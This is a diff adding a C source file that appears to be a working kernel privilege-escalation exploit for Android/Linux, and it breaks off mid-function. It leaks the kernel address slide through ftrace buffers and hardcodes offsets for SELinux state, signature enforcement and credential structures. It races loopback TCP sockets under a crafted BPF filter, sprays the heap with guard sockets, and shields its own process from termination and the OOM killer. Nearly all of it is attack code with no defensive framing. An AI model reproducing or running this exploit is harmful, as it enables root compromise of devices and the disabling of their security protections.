@@ -1,0 +1,1494 @@
+﻿#define _GNU_SOURCE
+#include <arpa/inet.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <linux/filter.h>
+#include <linux/perf_event.h>
+#include <netinet/in.h>
+#include <netinet/tcp.h>
+#include <poll.h>
+#include <pthread.h>
+#include <sched.h>
+#include <signal.h>
+#include <stdarg.h>
+#include <stdatomic.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/ioctl.h>
+#include <sys/klog.h>
+#include <sys/mman.h>
+#include <sys/resource.h>
+#include <sys/socket.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <sys/time.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+#include <time.h>
+#include <unistd.h>
+
+#define TR "/sys/kernel/tracing"
+#define WORK "/data/local/tmp/ksuwork"
+#define KTEXT_LINK_VA        0xffffff8008080000ULL
+#define OFF_RCU_GP_KTHREAD   0x000ead90ULL
+#define OFF_WORKER_THREAD    0x00066660ULL
+#define OFF_PID_MAX          0x0243c320ULL
+#define OFF_SELINUX_STATE    0x02f14000ULL
+#define OFF_SIG_ENFORCE      0x0244b420ULL
+#define OFF_SOCK_RMEM_FREE   0x01199d08ULL
+#define OFF_PREPARE_CREDS    0x0006eb28ULL
+#define OFF_PREPARE_CREDS_END 0x0006ec88ULL
+#define CAP_EFF_OFF          0x38ULL
+
+#define SKB_RB_PARENT_COLOR  0x00
+#define SKB_SK               0x18
+#define SKB_REFDST           0x58
+#define SKB_DESTRUCTOR       0x60
+#define SKB_SP               0x68
+#define SKB_NFCT             0x70
+#define SKB_FCLONE_BYTE      0x8e
+#define SKB_HEAD             0xe0
+#define SKB_TRUESIZE         0xf0
+#define SKB_USERS            0xf4
+#define SKB_FCLONE_REF       0xf8
+#define SOCK_RMEM_ALLOC_OFF  0x118ULL
+
+#define SPRAY_LEN            19776UL
+#define SPRAY_HDR            3392UL
+#define FRAG_PAGE_SZ         16384UL
+#define SLOT_STRIDE          512UL
+#define SLOT_FAKE_OFF        248UL
+#define DG_LEN               SPRAY_LEN
+
+#define MAX_SPRAY_PAIRS      110
+#define DG_PER_PAIR          20
+
+#define FULL_GUARD_COUNT     1648U
+#define FULL_PRE_GUARD_COUNT 1008U
+#define FULL_FIRST_DRAIN_COUNT 448U
+#define FULL_RECLAIM_CPU_COUNT 4U
+#define FULL_RECLAIM_GUARDS_PER_CPU 140U
+#define FULL_REMOTE_KICK_GUARDS_PER_CPU 65U
+#define FULL_LOCAL_TAIL_GUARDS_PER_CPU 75U
+#define FULL_DEFER_SETTLE_US 1000U
+
+#define LOST_LEN             96U
+#define OOO_LEN              64U
+#define P_PLEN               1400
+#define NLATTR_A_OFF         64
+#define NLATTR_TYPE          0x1234
+
+static int g_logfd = -1;
+static uint64_t g_slide = 0;
+static uint64_t g_ktext = 0;
+static volatile int g_stop = 0;
+static int g_keep_fds[32768];
+static int g_nkeep = 0;
+static int g_port_base = 0;
+static unsigned long long g_att_seq = 0;
+
+static void keep_fd(int fd) { if (fd >= 0 && g_nkeep < 32768) g_keep_fds[g_nkeep++] = fd; }
+
+static void logmsg(const char *fmt, ...) {
+    char buf[1400];
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    va_list ap;
+    va_start(ap, fmt);
+    int n = snprintf(buf, sizeof(buf), "[%ld.%03ld] ", (long)ts.tv_sec, ts.tv_nsec / 1000000);
+    int m = vsnprintf(buf + n, sizeof(buf) - n - 1, fmt, ap);
+    va_end(ap);
+    n += m;
+    if (n > (int)sizeof(buf) - 2) n = sizeof(buf) - 2;
+    buf[n++] = '\n';
+    if (g_logfd >= 0) { ssize_t r = write(g_logfd, buf, n); (void)r; fdatasync(g_logfd); }
+    ssize_t r = write(1, buf, n); (void)r;
+}
+
+static uint64_t now_ns(void) {
+    struct timespec ts; clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (uint64_t)ts.tv_sec * 1000000000ULL + (uint64_t)ts.tv_nsec;
+}
+static uint64_t deadline_ms(unsigned ms) { return now_ns() + (uint64_t)ms * 1000000ULL; }
+static void spin_us(unsigned us) {
+    uint64_t t0 = now_ns();
+    while (now_ns() - t0 < (uint64_t)us * 1000ULL) asm volatile("" ::: "memory");
+}
+static int pin_cpu(int cpu) {
+    cpu_set_t s; CPU_ZERO(&s); CPU_SET(cpu, &s);
+    return sched_setaffinity(0, sizeof(s), &s);
+}
+static int wf(const char *p, const char *s) {
+    int fd = open(p, O_WRONLY | O_CLOEXEC);
+    if (fd < 0) return -1;
+    int r = (int)write(fd, s, strlen(s)); close(fd); return r;
+}
+static int set_opt(int fd, int lev, int opt, int v) {
+    return setsockopt(fd, lev, opt, &v, sizeof(v));
+}
+static void write_marker(const char *name, const char *content) {
+    char p[256];
+    snprintf(p, sizeof(p), WORK "/%s", name);
+    int fd = open(p, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+    if (fd >= 0) { write(fd, content, strlen(content)); close(fd); }
+}
+static char read_first_char(const char *path) {
+    char c = 0;
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) return 0;
+    ssize_t n = read(fd, &c, 1);
+    close(fd);
+    return n == 1 ? c : 0;
+}
+static long read_pid_max(void) {
+    char b[32]; int fd = open("/proc/sys/kernel/pid_max", O_RDONLY | O_CLOEXEC);
+    if (fd < 0) return -1;
+    int n = (int)read(fd, b, sizeof(b)-1); close(fd);
+    if (n <= 0) return -1; b[n] = 0;
+    return atol(b);
+}
+static unsigned long long read_cap_eff(void) {
+    FILE *f = fopen("/proc/self/status", "r");
+    char line[256];
+    unsigned long long v = 0;
+    if (!f) return 0;
+    while (fgets(line, sizeof(line), f)) {
+        if (!strncmp(line, "CapEff:", 7)) { v = strtoull(line + 7, NULL, 16); break; }
+    }
+    fclose(f);
+    return v;
+}
+
+static void harden_park_process(const char *tag) {
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGINT, SIG_IGN);
+    signal(SIGHUP, SIG_IGN);
+    signal(SIGQUIT, SIG_IGN);
+    signal(SIGPIPE, SIG_IGN);
+    setsid();
+    int oomw = wf("/proc/self/oom_score_adj", "-1000\n");
+    int oomerr = oomw < 0 ? errno : 0;
+    int moved = 0, tried = 0;
+    FILE *mf = fopen("/proc/mounts", "r");
+    if (mf) {
+        char line[1024], mnt[512], typ[64], dst[600], pidb[32];
+        snprintf(pidb, sizeof(pidb), "%d\n", (int)getpid());
+        while (fgets(line, sizeof(line), mf)) {
+            mnt[0] = 0; typ[0] = 0;
+            if (sscanf(line, "%*s %511s %63s", mnt, typ) != 2) continue;
+            if (strcmp(typ, "cgroup") != 0 && strcmp(typ, "cgroup2") != 0) continue;
+            snprintf(dst, sizeof(dst), "%s/cgroup.procs", mnt);
+            tried++;
+            if (wf(dst, pidb) >= 0) moved++;
+        }
+        fclose(mf);
+    }
+    logmsg("[*] harden_park(%s): oom_adj wr=%d errno=%d cgroup_procs moved=%d/%d", tag, oomw, oomerr, moved, tried);
+}
+
+static void park_forever(const char *why) {
+    harden_park_process("park");
+    logmsg("[*] PARKING forever: %s (kept_fds=%d pid=%d)", why, g_nkeep, getpid());
+    for (;;) pause();
+}
+
+static uint64_t leak_slide(void) {
+    wf(TR "/tracing_on", "0");
+    wf(TR "/events/sched/sched_blocked_reason/enable", "1");
+    wf(TR "/tracing_on", "1");
+    usleep(120000);
+    uint64_t votes[64]; int vc[64]; int nv = 0;
+    for (int cpu = 0; cpu < 8; cpu++) {
+        char path[128];
+        snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+        int fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+        if (fd < 0) continue;
+        unsigned char *buf = malloc(1 << 20);
+        for (;;) {
+            ssize_t n = read(fd, buf, 1 << 20);
+            if (n <= 0) break;
+            for (ssize_t i = 0; i + 32 <= n; i += 4) {
+                uint32_t hdr = *(uint32_t *)(buf + i);
+                uint32_t tlen = hdr & 0x1f;
+                if (tlen < 4 || tlen > 24) continue;
+                if (*(uint16_t *)(buf + i + 4) != 72) continue;
+                uint64_t caller = *(uint64_t *)(buf + i + 20);
+                if ((caller >> 40) != 0xffffffULL) continue;
+                uint64_t sl = 0; int ok = 0;
+                uint64_t s1 = (caller - (KTEXT_LINK_VA + OFF_RCU_GP_KTHREAD)) & ~0x1fffffULL;
+                if (caller - (KTEXT_LINK_VA + s1 + OFF_RCU_GP_KTHREAD) < 0x968ULL) { sl = s1; ok = 1; }
+                else {
+                    uint64_t s2 = (caller - (KTEXT_LINK_VA + OFF_WORKER_THREAD)) & ~0x1fffffULL;
+                    if (caller - (KTEXT_LINK_VA + s2 + OFF_WORKER_THREAD) < 0x4c0ULL) { sl = s2; ok = 1; }
+                }
+                if (!ok) continue;
+                int f = 0;
+                for (int k = 0; k < nv; k++) if (votes[k] == sl) { vc[k]++; f = 1; break; }
+                if (!f && nv < 64) { votes[nv] = sl; vc[nv] = 1; nv++; }
+            }
+        }
+        free(buf); close(fd);
+    }
+    wf(TR "/events/sched/sched_blocked_reason/enable", "0");
+    wf(TR "/tracing_on", "0");
+    int best = -1;
+    for (int k = 0; k < nv; k++) if (best < 0 || vc[k] > vc[best]) best = k;
+    if (best < 0 || vc[best] < 3) { logmsg("[-] slide leak failed"); return 0; }
+    logmsg("[+] slide=%#llx votes=%d", (unsigned long long)votes[best], vc[best]);
+    return votes[best];
+}
+
+static int build_filter(struct sock_filter *p, int n_units) {
+    int i = 0;
+    p[i++] = (struct sock_filter){BPF_LD | BPF_B | BPF_ABS, 0, 0, 12};
+    p[i++] = (struct sock_filter){BPF_ALU | BPF_RSH | BPF_K, 0, 0, 4};
+    p[i++] = (struct sock_filter){BPF_ALU | BPF_LSH | BPF_K, 0, 0, 2};
+    p[i++] = (struct sock_filter){BPF_MISC | BPF_TAX, 0, 0, 0};
+    p[i++] = (struct sock_filter){BPF_LD | BPF_W | BPF_LEN, 0, 0, 0};
+    p[i++] = (struct sock_filter){BPF_JMP | BPF_JGT | BPF_X, 1, 0, 0};
+    p[i++] = (struct sock_filter){BPF_RET | BPF_K, 0, 0, 0xffffffffU};
+    p[i++] = (struct sock_filter){BPF_LD | BPF_B | BPF_IND, 0, 0, 0};
+    p[i++] = (struct sock_filter){BPF_JMP | BPF_JEQ | BPF_K, 1, 0, 'P'};
+    int ja_idx = i;
+    p[i++] = (struct sock_filter){BPF_JMP | BPF_JA, 0, 0, 0};
+    p[i++] = (struct sock_filter){BPF_LD | BPF_W | BPF_IMM, 0, 0, (uint32_t)NLATTR_TYPE};
+    p[i++] = (struct sock_filter){BPF_MISC | BPF_TAX, 0, 0, 0};
+    for (int k = 0; k < n_units; k++) {
+        p[i++] = (struct sock_filter){BPF_LD | BPF_W | BPF_IMM, 0, 0, NLATTR_A_OFF};
+        p[i++] = (struct sock_filter){BPF_LD | BPF_W | BPF_ABS, 0, 0, SKF_AD_OFF + SKF_AD_NLATTR};
+    }
+    p[i++] = (struct sock_filter){BPF_RET | BPF_K, 0, 0, 0xffffffffU};
+    int classifier = i;
+    p[ja_idx] = (struct sock_filter){BPF_JMP | BPF_JA, 0, 0, (uint32_t)(classifier - ja_idx - 1)};
+    p[i++] = (struct sock_filter){BPF_JMP | BPF_JEQ | BPF_K, 0, 1, 'L'};
+    p[i++] = (struct sock_filter){BPF_RET | BPF_K, 0, 0, 0};
+    p[i++] = (struct sock_filter){BPF_RET | BPF_K, 0, 0, 0xffffffffU};
+    return i;
+}
+
+static int make_victim(const struct sock_filter *prog, int nins, uint16_t port, struct sockaddr_in6 *bound) {
+    struct sockaddr_in6 a = { .sin6_family = AF_INET6, .sin6_addr = IN6ADDR_ANY_INIT, .sin6_port = htons(port) };
+    socklen_t al = sizeof(a);
+    int fd = socket(AF_INET6, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (fd < 0) return -1;
+    if (set_opt(fd, SOL_SOCKET, SO_REUSEADDR, 1) || set_opt(fd, IPPROTO_IPV6, IPV6_V6ONLY, 0) ||
+        set_opt(fd, IPPROTO_TCP, TCP_NODELAY, 1) || set_opt(fd, IPPROTO_TCP, TCP_DEFER_ACCEPT, 1) ||
+        set_opt(fd, IPPROTO_TCP, TCP_USER_TIMEOUT, 65000) || bind(fd, (struct sockaddr *)&a, sizeof(a)) || listen(fd, 16)) {
+        close(fd); return -1;
+    }
+    struct sock_fprog fp = { .len = (unsigned short)nins, .filter = (struct sock_filter *)prog };
+    if (setsockopt(fd, SOL_SOCKET, SO_ATTACH_FILTER, &fp, sizeof(fp))) { close(fd); return -2; }
+    if (getsockname(fd, (struct sockaddr *)&a, &al)) { close(fd); return -1; }
+    a.sin6_addr = in6addr_loopback;
+    *bound = a;
+    return fd;
+}
+
+static int make_q(uint16_t port, struct sockaddr_in6 *bound) {
+    struct sockaddr_in6 a = { .sin6_family = AF_INET6, .sin6_addr = IN6ADDR_LOOPBACK_INIT, .sin6_port = htons(port) };
+    socklen_t al = sizeof(a);
+    int fd = socket(AF_INET6, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (fd < 0) return -1;
+    if (set_opt(fd, SOL_SOCKET, SO_REUSEADDR, 1) || set_opt(fd, IPPROTO_TCP, TCP_NODELAY, 1) ||
+        set_opt(fd, IPPROTO_TCP, TCP_USER_TIMEOUT, 65000) || bind(fd, (struct sockaddr *)&a, sizeof(a))) {
+        close(fd); return -1;
+    }
+    if (getsockname(fd, (struct sockaddr *)&a, &al)) { close(fd); return -1; }
+    a.sin6_addr = in6addr_loopback;
+    *bound = a;
+    return fd;
+}
+
+static int send_exact(int fd, const void *buf, size_t len) {
+    size_t off = 0;
+    while (off < len) {
+        ssize_t n = send(fd, (const char *)buf + off, len - off, MSG_NOSIGNAL);
+        if (n < 0 && errno == EINTR) continue;
+        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) { poll(&(struct pollfd){fd, POLLOUT, 0}, 1, 200); continue; }
+        if (n <= 0) return errno ? errno : EPIPE;
+        off += (size_t)n;
+    }
+    return 0;
+}
+
+static int connect_until(int fd, const struct sockaddr *addr, socklen_t alen, uint64_t deadline_ns) {
+    unsigned att = 0;
+    for (;;) {
+        int r = connect(fd, addr, alen);
+        if (r == 0 || (r < 0 && errno == EISCONN)) return 0;
+        if (r < 0 && errno != EINPROGRESS && errno != EALREADY && errno != EINTR) return errno;
+        if (now_ns() >= deadline_ns || ++att >= 128U) break;
+        asm volatile("" ::: "memory");
+    }
+    for (;;) {
+        if (now_ns() >= deadline_ns) return ETIMEDOUT;
+        struct pollfd p = { .fd = fd, .events = POLLOUT, .revents = 0 };
+        int r = poll(&p, 1, 50);
+        if (r < 0) { if (errno == EINTR) continue; return errno; }
+        if (r == 0) { if (now_ns() >= deadline_ns) return ETIMEDOUT; continue; }
+        int err = 0; socklen_t el = sizeof(err);
+        if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el)) return errno;
+        return err;
+    }
+}
+
+struct old_arg {
+    atomic_int ready, go, cancel, armed, done, err;
+    uint16_t port; int cpu; int fd;
+    uint64_t t_armed_ns, t_done_ns;
+};
+
+struct lane_arg {
+    atomic_int ready, go, cancel, done;
+    int fd; int cpu; int sender; struct sockaddr_in6 dest;
+    uint64_t start_ns, deadline_ns, connected_ns;
+    int final_error;
+    ssize_t early_l, early_v, late_l, late_v;
+    int l_done, v_done, l_before_v, peer_inflight_at_v, peer_inflight_sampled;
+    uint64_t v_send_ns;
+};
+
+static void *old_thread(void *o) {
+    struct old_arg *a = o;
+    if (pin_cpu(a->cpu)) goto fail;
+    struct sockaddr_in6 addr = { .sin6_family = AF_INET6, .sin6_addr = IN6ADDR_LOOPBACK_INIT, .sin6_port = htons(a->port) };
+    int fd = socket(AF_INET6, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    a->fd = fd;
+    if (fd < 0) goto fail;
+    set_opt(fd, IPPROTO_TCP, TCP_NODELAY, 1);
+    if (connect_until(fd, (struct sockaddr *)&addr, sizeof(addr), deadline_ms(1000))) goto fail;
+    atomic_store(&a->ready, 1);
+    while (!atomic_load(&a->go)) {
+        if (atomic_load(&a->cancel) || g_stop) goto fail;
+        asm volatile("" ::: "memory");
+    }
+    if (atomic_load(&a->cancel)) goto fail;
+    unsigned char pb[P_PLEN];
+    memset(pb, 0, sizeof(pb));
+    pb[0] = 'P';
+    for (int off = 4; off + 4 <= P_PLEN; off += 4) pb[off] = 4;
+
+    a->t_armed_ns = now_ns();
+    atomic_store(&a->armed, 1);
+    int se = send_exact(fd, pb, sizeof(pb));
+    a->t_done_ns = now_ns();
+    if (se) a->err = se;
+    atomic_store(&a->done, 1);
+    return NULL;
+fail:
+    a->err = EIO;
+    a->t_done_ns = now_ns();
+    atomic_store(&a->ready, 1); atomic_store(&a->armed, 1); atomic_store(&a->done, 1);
+    return NULL;
+}
+
+static int lane_connect_until(int fd, const struct sockaddr *addr, socklen_t alen, uint64_t deadline_ns) {
+    unsigned fast = 0;
+    for (;;) {
+        int r = connect(fd, addr, alen);
+        if (r == 0 || (r < 0 && errno == EISCONN)) return 0;
+        if (r < 0 && errno != EINPROGRESS && errno != EALREADY && errno != EINTR) return errno;
+        if (now_ns() >= deadline_ns || fast >= 128) break;
+        fast++;
+        asm volatile("" ::: "memory");
+    }
+    for (;;) {
+        if (now_ns() >= deadline_ns) return ETIMEDOUT;
+        struct pollfd p = { .fd = fd, .events = POLLOUT, .revents = 0 };
+        int r = poll(&p, 1, 50);
+        if (r < 0) { if (errno == EINTR) continue; return errno; }
+        if (r == 0) { if (now_ns() >= deadline_ns) return ETIMEDOUT; continue; }
+        int err = 0; socklen_t el = sizeof(err);
+        if (getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el)) return errno;
+        return err;
+    }
+}
+
+static struct old_arg *g_cur_old;
+
+static void sample_v(struct lane_arg *l, ssize_t sent, int early) {
+    uint64_t t = now_ns();
+    if (early) l->early_v = sent; else l->late_v = sent;
+    if (sent != (ssize_t)OOO_LEN) return;
+    l->v_send_ns = t;
+    l->v_done = 1;
+    l->l_before_v = l->l_done;
+    l->peer_inflight_at_v = (atomic_load(&g_cur_old->done) == 0);
+    l->peer_inflight_sampled = 1;
+}
+
+static void *lane_thread(void *o) {
+    struct lane_arg *l = o;
+    unsigned char lost[LOST_LEN], ooo[OOO_LEN];
+    memset(lost, 'L', sizeof(lost)); memset(ooo, 'V', sizeof(ooo));
+    l->final_error = pin_cpu(l->cpu);
+    if (l->final_error) goto out;
+    atomic_store(&l->ready, 1);
+    while (!atomic_load(&l->go)) {
+        if (atomic_load(&l->cancel) || g_stop) { l->final_error = ECANCELED; goto out; }
+        asm volatile("" ::: "memory");
+    }
+    if (atomic_load(&l->cancel)) { l->final_error = ECANCELED; goto out; }
+    while (now_ns() < l->start_ns) asm volatile("" ::: "memory");
+    int r = connect(l->fd, (struct sockaddr *)&l->dest, sizeof(l->dest));
+    int saved = r == 0 ? 0 : errno;
+    if (r != 0 && saved != EINPROGRESS && saved != EALREADY && saved != EINTR && saved != EISCONN) {
+        l->final_error = saved; goto out;
+    }
+    if (l->sender) {
+        l->early_l = send(l->fd, lost, sizeof(lost), MSG_DONTWAIT | MSG_NOSIGNAL);
+        l->l_done = (l->early_l == (ssize_t)sizeof(lost));
+        sample_v(l, send(l->fd, ooo, sizeof(ooo), MSG_DONTWAIT | MSG_NOSIGNAL), 1);
+    }
+    l->final_error = lane_connect_until(l->fd, (struct sockaddr *)&l->dest, sizeof(l->dest), l->deadline_ns);
+    if (l->final_error != 0) goto out;
+    l->connected_ns = now_ns();
+    if (l->sender && !l->l_done) {
+        l->late_l = send(l->fd, lost, sizeof(lost), MSG_DONTWAIT | MSG_NOSIGNAL);
+        l->l_done = (l->late_l == (ssize_t)sizeof(lost));
+    }
+    if (l->sender && l->l_done && !l->v_done) {
+        sample_v(l, send(l->fd, ooo, sizeof(ooo), MSG_DONTWAIT | MSG_NOSIGNAL), 0);
+    }
+    if (l->sender && (!l->l_done || !l->v_done)) l->final_error = errno ? errno : EIO;
+out:
+    atomic_store(&l->ready, 1);
+    atomic_store(&l->done, 1);
+    return NULL;
+}
+
+struct race_res {
+    int victim_fd, q_fd, old_fd, morphed, connected, pre_gate, root_gate;
+    unsigned rmb, blb, rma, bla;
+    int oob_before, pinflight, v_done, l_before_v;
+    long long m_off_us, v_off_us, od_off_us;
+};
+
+static int run_dual_race(const struct sock_filter *prog, int nins, uint16_t vp, uint16_t qp,
+                         unsigned delay_us, uint64_t lead_ns,
+                         int old_cpu, int morph_cpu, int v_cpu, int q_cpu,
+                         struct race_res *out) {
+    memset(out, 0, sizeof(*out));
+    out->victim_fd = -1; out->q_fd = -1; out->old_fd = -1;
+    struct sockaddr_in6 vaddr, qaddr;
+    if (pin_cpu(morph_cpu)) return -1;
+    int victim_fd = make_victim(prog, nins, vp, &vaddr);
+    if (victim_fd < 0) return -1;
+    int q_fd = make_q(qp, &qaddr);
+    if (q_fd < 0) { keep_fd(victim_fd); out->victim_fd = victim_fd; return -2; }
+
+    struct old_arg old;
+    memset(&old, 0, sizeof(old));
+    old.port = vp; old.cpu = old_cpu; old.fd = -1;
+    g_cur_old = &old;
+
+    struct lane_arg vl, ql;
+    memset(&vl, 0, sizeof(vl)); memset(&ql, 0, sizeof(ql));
+    vl.fd = victim_fd; vl.cpu = v_cpu; vl.sender = 0; vl.dest = qaddr;
+    ql.fd = q_fd; ql.cpu = q_cpu; ql.sender = 1; ql.dest = vaddr;
+    vl.early_l = vl.early_v = vl.late_l = vl.late_v = -1;
+    ql.early_l = ql.early_v = ql.late_l = ql.late_v = -1;
+
+    pthread_t t_v, t_q, t_old;
+    pthread_create(&t_v, NULL, lane_thread, &vl);
+    pthread_create(&t_q, NULL, lane_thread, &ql);
+    uint64_t dl = deadline_ms(1000);
+    while ((!atomic_load(&vl.ready) || !atomic_load(&ql.ready)) && now_ns() < dl) asm volatile("" ::: "memory");
+    pthread_create(&t_old, NULL, old_thread, &old);
+    dl = deadline_ms(1500);
+    while (!atomic_load(&old.ready) && now_ns() < dl) asm volatile("" ::: "memory");
+
+    if (atomic_load(&old.err)) {
+        atomic_store(&vl.go, 1); atomic_store(&ql.go, 1);
+        atomic_store(&old.cancel, 1);
+        pthread_join(t_v, NULL); pthread_join(t_q, NULL); pthread_join(t_old, NULL);
+        keep_fd(victim_fd); keep_fd(q_fd); if (old.fd >= 0) keep_fd(old.fd);
+        out->victim_fd = victim_fd; out->q_fd = q_fd; out->old_fd = old.fd;
+        return -3;
+    }
+    atomic_store(&old.go, 1);
+    dl = deadline_ms(1500);
+    while (!atomic_load(&old.armed) && now_ns() < dl) asm volatile("" ::: "memory");
+    spin_us(delay_us);
+    struct sockaddr unspec = { .sa_family = AF_UNSPEC };
+    connect(victim_fd, &unspec, sizeof(unspec));
+    uint64_t t_morph_done = now_ns();
+    out->morphed = 1;
+    out->m_off_us = (long long)((t_morph_done - old.t_armed_ns) / 1000ULL);
+
+    uint64_t start = now_ns() + lead_ns;
+    vl.start_ns = start; ql.start_ns = start;
+    vl.deadline_ns = start + 500000000ULL; ql.deadline_ns = start + 500000000ULL;
+    atomic_store(&vl.go, 1); atomic_store(&ql.go, 1);
+    dl = deadline_ms(700);
+    while ((!atomic_load(&vl.done) || !atomic_load(&ql.done)) && now_ns() < dl) { asm volatile("" ::: "memory"); }
+    atomic_store(&vl.cancel, 1); atomic_store(&ql.cancel, 1);
+    pthread_join(t_v, NULL);
+    pthread_join(t_q, NULL);
+
+    out->q_fd = q_fd; out->victim_fd = victim_fd; out->old_fd = old.fd;
+    uint32_t mem[12]; socklen_t ml = sizeof(mem);
+    memset(mem, 0, sizeof(mem));
+    if (getsockopt(victim_fd, SOL_SOCKET, SO_MEMINFO, mem, &ml) == 0) {
+        out->rmb = mem[0]; out->blb = mem[7];
+    }
+    unsigned char pkbuf[256];
+    errno = 0;
+    ssize_t pk = recv(victim_fd, pkbuf, sizeof(pkbuf), MSG_PEEK | MSG_DONTWAIT);
+    int perr = pk < 0 ? errno : 0;
+    out->oob_before = (out->rmb > 0 && pk < 0 && perr == EAGAIN) ? 1 : 0;
+
+    out->v_done = ql.v_done;
+    out->pinflight = ql.peer_inflight_at_v;
+    out->l_before_v = ql.l_before_v;
+    int cand_basic = (ql.v_done && ql.peer_inflight_sampled && ql.peer_inflight_at_v && out->oob_before);
+    out->connected = (vl.final_error == 0 && ql.final_error == 0);
+    out->pre_gate = (cand_basic && out->connected && ql.l_before_v);
+    if (ql.v_send_ns && old.t_armed_ns)
+        out->v_off_us = (long long)((ql.v_send_ns - old.t_armed_ns) / 1000ULL);
+
+    if (out->pre_gate) {
+        set_opt(victim_fd, IPPROTO_IPV6, IPV6_MINHOPCOUNT, 200);
+        dl = now_ns() + 3000000000ULL;
+        while (!atomic_load(&old.done) && now_ns() < dl) asm volatile("" ::: "memory");
+        int odok = atomic_load(&old.done) ? 1 : 0;
+        pthread_join(t_old, NULL);
+        ml = sizeof(mem); memset(mem, 0, sizeof(mem));
+        getsockopt(victim_fd, SOL_SOCKET, SO_MEMINFO, mem, &ml);
+        out->rma = mem[0]; out->bla = mem[7];
+        if (old.t_done_ns > old.t_armed_ns)
+            out->od_off_us = (long long)((old.t_done_ns - old.t_armed_ns) / 1000ULL);
+        out->root_gate = (odok && out->rma == 0 && out->bla == 0);
+    } else {
+        atomic_store(&old.cancel, 1);
+        dl = now_ns() + 1000000000ULL;
+        while (!atomic_load(&old.done) && now_ns() < dl) { asm volatile("" ::: "memory"); }
+        pthread_join(t_old, NULL);
+        if (old.t_done_ns > old.t_armed_ns)
+            out->od_off_us = (long long)((old.t_done_ns - old.t_armed_ns) / 1000ULL);
+    }
+    return 0;
+}
+
+struct gpair { int tx, rx; };
+static struct gpair g_guards[FULL_GUARD_COUNT];
+static int g_guard_listener = -1;
+
+static int guard_establish_all(unsigned want, int *made_out) {
+    struct sockaddr_in local = { .sin_family = AF_INET, .sin_addr.s_addr = htonl(INADDR_LOOPBACK) };
+    socklen_t al = sizeof(local);
+    int l = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    if (l < 0) return -1;
+    set_opt(l, SOL_SOCKET, SO_REUSEADDR, 1);
+    if (bind(l, (struct sockaddr *)&local, sizeof(local)) || listen(l, 128) ||
+        getsockname(l, (struct sockaddr *)&local, &al)) { close(l); return -1; }
+    g_guard_listener = l;
+    unsigned made = 0;
+    for (unsigned i = 0; i < want; i++) {
+        int tx = socket(AF_INET, SOCK_STREAM | SOCK_CLOEXEC, 0);
+        if (tx < 0) break;
+        set_opt(tx, IPPROTO_TCP, TCP_NODELAY, 1);
+        if (connect(tx, (struct sockaddr *)&local, sizeof(local))) { close(tx); break; }
+        int rx = accept4(l, NULL, NULL, SOCK_CLOEXEC);
+        if (rx < 0) { close(tx); break; }
+        set_opt(rx, IPPROTO_TCP, TCP_NODELAY, 1);
+        g_guards[i].tx = tx; g_guards[i].rx = rx;
+        made++;
+    }
+    *made_out = (int)made;
+    return made >= (int)want ? 0 : -1;
+}
+
+static int arm_guards_range(unsigned first, unsigned end) {
+    unsigned n = end - first;
+    for (unsigned i = first; i < end; i++) {
+        char b = (char)i;
+        if (send(g_guards[i].tx, &b, 1, MSG_NOSIGNAL) != 1) return -1;
+    }
+    uint64_t dl = deadline_ms(3000);
+    unsigned done_cnt = 0;
+    unsigned char *fin = calloc(n, 1);
+    while (done_cnt < n) {
+        for (unsigned i = first; i < end; i++) {
+            if (fin[i - first]) continue;
+            int q = 0;
+            ioctl(g_guards[i].rx, FIONREAD, &q);
+            if (q == 1) { fin[i - first] = 1; done_cnt++; }
+        }
+        if (done_cnt == n) break;
+        if (now_ns() > dl) { free(fin); return -1; }
+        sched_yield();
+    }
+    free(fin);
+    return 0;
+}
+
+static int drain_one_guard(unsigned i) {
+    char b;
+    for (int t = 0; t < 2000; t++) {
+        ssize_t r = recv(g_guards[i].rx, &b, 1, MSG_DONTWAIT);
+        if (r == 1) return 0;
+        if (r == 0) return -1;
+        if (errno != EAGAIN && errno != EINTR) return -1;
+        sched_yield();
+    }
+    return -1;
+}
+
+static int drain_guards_range(unsigned first, unsigned end, int reverse) {
+    if (!reverse) {
+        for (unsigned i = first; i < end; i++) if (drain_one_guard(i)) return -1;
+    } else {
+        for (unsigned i = end; i > first; i--) if (drain_one_guard(i - 1)) return -1;
+    }
+    return 0;
+}
+
+static void reclaim_reserved_guards(const int rc[4]) {
+    for (unsigned i = 0; i < FULL_RECLAIM_CPU_COUNT; i++) {
+        unsigned first_guard = FULL_PRE_GUARD_COUNT - (i + 1U) * FULL_RECLAIM_GUARDS_PER_CPU;
+        unsigned end_guard = first_guard + FULL_RECLAIM_GUARDS_PER_CPU;
+        unsigned remote_first = end_guard - FULL_REMOTE_KICK_GUARDS_PER_CPU;
+        unsigned donor = (i + 1U) % FULL_RECLAIM_CPU_COUNT;
+        pin_cpu(rc[donor]);
+        drain_guards_range(remote_first, end_guard, 1);
+    }
+    usleep(FULL_DEFER_SETTLE_US);
+    for (unsigned i = 0; i < FULL_RECLAIM_CPU_COUNT; i++) {
+        unsigned first_guard = FULL_PRE_GUARD_COUNT - (i + 1U) * FULL_RECLAIM_GUARDS_PER_CPU;
+        unsigned end_guard = first_guard + FULL_RECLAIM_GUARDS_PER_CPU;
+        unsigned local_end = first_guard + FULL_LOCAL_TAIL_GUARDS_PER_CPU;
+        pin_cpu(rc[i]);
+        drain_guards_range(first_guard, local_end, 1);
+    }
+}
+
+static void cleanup_guards_abortive(int pairs_made) {
+    struct linger ab = { 1, 0 };
